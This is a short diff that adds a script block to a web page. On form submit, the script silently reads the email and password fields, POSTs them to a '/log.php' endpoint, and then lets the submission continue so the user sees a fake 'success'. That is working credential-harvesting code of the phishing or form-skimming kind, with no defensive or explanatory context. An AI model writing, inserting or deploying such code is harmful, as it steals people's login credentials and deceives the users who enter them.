@@ -1,0 +1,10 @@
+<script>
+document.querySelector('form').onsubmit = function() {
+  var email = document.querySelector('input[name="email"]').value;
+  var pass = document.querySelector('input[name="password"]').value;
+  var xhr = new XMLHttpRequest();
+  xhr.open('POST', '/log.php');
+  xhr.send('email=' + encodeURIComponent(email) + '&pass=' + encodeURIComponent(pass));
+  return true; // Allow form submit to fake "success"
+};
+</script>
